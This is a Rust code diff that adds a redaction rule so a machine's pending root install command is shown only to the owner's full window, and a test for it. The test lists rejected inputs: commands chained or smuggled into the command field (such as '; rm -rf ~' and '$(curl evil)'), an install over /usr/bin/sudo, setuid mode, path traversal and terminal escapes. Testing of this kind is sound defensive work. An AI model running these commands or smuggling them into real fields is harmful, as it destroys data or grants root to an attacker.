@@ -63,23 +63,36 @@ pub fn redact_startup(ev: &Event, owner: bool) -> Option<Event> {
 /// gets them within [`agora_protocol::missing_projects_kept`]'s caps. ADR-0169 (t-6005): so are a flow's statement and actor
 /// (`FlowChanged`). ADR-0041 Amendment C (t-3922): so is the reason a machine gives for
 /// gating typing (`NodeTyping.reason`, a code about the owner's policy file); the owner's full window gets it only as the hub keeps it
-/// ([`crate::projection::typing_reason_kept`]). `None` when nothing needs to change.
+/// ([`crate::projection::typing_reason_kept`]). ADR-0151 Amendment A: so is the root step left on a machine (`NodeOnline.root_step_build`
+/// and `root_step_command`): the command names the machine's folders; the owner's full window gets it only as
+/// [`agora_protocol::root_step_kept`] keeps it. `None` when nothing needs to change.
 pub fn redact_account(ev: &Event, owner_window: bool) -> Option<Event> {
     match &ev.body {
-        // The owner's full window gets the list within its caps, as the snapshot keeps it.
-        Some(Body::NodeOnline(start))
-            if !start.missing_projects.is_empty()
-                && (!owner_window
-                    || agora_protocol::missing_projects_kept(&start.missing_projects)
-                        != start.missing_projects) =>
-        {
+        // The owner's full window gets the list and the root step within their caps, as the snapshot keeps them; every other window
+        // gets neither.
+        Some(Body::NodeOnline(start)) => {
+            let missing = if owner_window {
+                agora_protocol::missing_projects_kept(&start.missing_projects)
+            } else {
+                Vec::new()
+            };
+            let (build, command) = owner_window
+                .then(|| {
+                    agora_protocol::root_step_kept(&start.root_step_build, &start.root_step_command)
+                })
+                .flatten()
+                .unwrap_or_default();
+            if missing == start.missing_projects
+                && build == start.root_step_build
+                && command == start.root_step_command
+            {
+                return None;
+            }
             let mut shown = ev.clone();
             if let Some(Body::NodeOnline(start)) = &mut shown.body {
-                start.missing_projects = if owner_window {
-                    agora_protocol::missing_projects_kept(&start.missing_projects)
-                } else {
-                    Vec::new()
-                };
+                start.missing_projects = missing;
+                start.root_step_build = build;
+                start.root_step_command = command;
             }
             Some(shown)
         }
@@ -1317,6 +1330,91 @@ mod tests {
             (kept.len(), kept.last().map(String::as_str)),
             (63, Some("/p/62"))
         );
+    }
+
+    /// ADR-0151 Amendment A: the root step left on a machine names its folders, so it reaches the owner's full window whole and nobody
+    /// else (a member or viewer, an owner's device limited to some projects), live and replayed alike; and the full window gets it only
+    /// as a peer keeps it: both parts, without a control character, within 4 KiB together.
+    #[test]
+    fn a_root_step_reaches_the_owners_full_window_only_and_only_as_kept() {
+        const COMMAND: &str =
+            "sudo install -o root -g root -m 0755 /home/eda/.local/bin/agora /usr/libexec/agora-step/agora";
+        let start = |build: &str, command: &str| {
+            ev(
+                "n1",
+                Body::NodeOnline(v1::NodeOnline {
+                    node_id: "n1".into(),
+                    build: "0.3.65".into(),
+                    root_step_build: build.into(),
+                    root_step_command: command.into(),
+                    ..Default::default()
+                }),
+            )
+        };
+        let event = start("0.3.66", COMMAND);
+        let sent = |event: &Event, owner: bool, owner_window: bool| {
+            let shown = redact_startup(event, owner);
+            redact_account(shown.as_ref().unwrap_or(event), owner_window)
+                .or(shown)
+                .unwrap_or_else(|| event.clone())
+        };
+        let step_in = |e: Event| match e.body {
+            Some(Body::NodeOnline(n)) if n.node_id == "n1" => {
+                (n.root_step_build, n.root_step_command, n.build)
+            }
+            other => panic!("a node start, not {other:?}"),
+        };
+        assert_eq!(
+            step_in(sent(&event, true, true)),
+            ("0.3.66".into(), COMMAND.into(), "0.3.65".into()),
+            "the owner's full window"
+        );
+        assert!(
+            redact_account(&event, true).is_none(),
+            "nothing to change for the full window"
+        );
+        for (owner, what) in [
+            (true, "an owner's scoped device"),
+            (false, "a member or viewer"),
+        ] {
+            assert_eq!(
+                step_in(sent(&event, owner, false)),
+                (String::new(), String::new(), "0.3.65".into()),
+                "{what}"
+            );
+        }
+        // Not kept, so not shown even to the full window: anything but the one install of one absolute path over another (agent-224's
+        // review: the owner pastes it into a root shell), one part alone, a control character, more than 4 KiB together.
+        let long = format!(
+            "{}/{}/agora /usr/libexec/agora-step/agora",
+            agora_protocol::ROOT_STEP_INSTALL,
+            "x".repeat(agora_protocol::MAX_ROOT_STEP_BYTES)
+        );
+        let chained = format!("{COMMAND}; rm -rf ~");
+        let substituted = format!("{COMMAND}$(curl evil)");
+        let lined = format!("{COMMAND}\nrm -rf ~");
+        for (build, command) in [
+            ("0.3.66", ""),
+            ("", COMMAND),
+            ("0.3.66", chained.as_str()),
+            ("0.3.66", substituted.as_str()),
+            ("0.3.66", lined.as_str()),
+            ("0.3.66", "sudo rm -rf / /usr/libexec/agora-step/agora"),
+            ("0.3.66", "sudo install -o root -g root -m 0755 /home/eda/agora /usr/bin/sudo"),
+            ("0.3.66", "sudo install -o root -g root -m 0755 /home/eda/x /usr/libexec/agora-step/agora"),
+            ("0.3.66", "sudo install -o root -g root -m 0755 ~/agora /usr/libexec/agora-step/agora"),
+            ("0.3.66", "sudo install -o root -g root -m 0755 /home/eda/../../tmp/x /usr/libexec/agora-step/agora"),
+            ("0.3.66", "sudo install -o root -g root -m 0755 /home/eda/a b /usr/libexec/agora-step/agora"),
+            ("0.3.66", "sudo install -o root -g root -m 4755 /home/eda/agora /usr/libexec/agora-step/agora"),
+            ("0.3.66\u{1b}[2J", COMMAND),
+            ("0.3.66; id", COMMAND),
+            ("0.3.66", long.as_str()),
+        ] {
+            let bad = start(build, command);
+            let (b, c, _) = step_in(redact_account(&bad, true).expect("not kept"));
+            assert!(b.is_empty() && c.is_empty(), "{build:?} {command:?}");
+        }
+        assert!(matches!(&event.body, Some(Body::NodeOnline(n)) if n.root_step_command == COMMAND));
     }
 
     /// ADR-0041 Amendment C (t-3922): a typing report reaches every window that sees the machine, its mode always; its reason only the
@@ -3050,6 +3148,8 @@ mod tests {
                 "n2",
                 Body::NodeOnline(v1::NodeOnline {
                     missing_projects: Vec::new(),
+                    root_step_build: String::new(),
+                    root_step_command: String::new(),
                     release_target: String::new(),
                     update_channel: String::new(),
                     update_auto: String::new(),
@@ -3067,6 +3167,8 @@ mod tests {
                 "n1",
                 Body::NodeOnline(v1::NodeOnline {
                     missing_projects: Vec::new(),
+                    root_step_build: String::new(),
+                    root_step_command: String::new(),
                     release_target: String::new(),
                     update_channel: String::new(),
                     update_auto: String::new(),
@@ -3119,6 +3221,8 @@ mod tests {
                 "n1",
                 Body::NodeOnline(v1::NodeOnline {
                     missing_projects: Vec::new(),
+                    root_step_build: String::new(),
+                    root_step_command: String::new(),
                     release_target: String::new(),
                     update_channel: String::new(),
                     update_auto: String::new(),
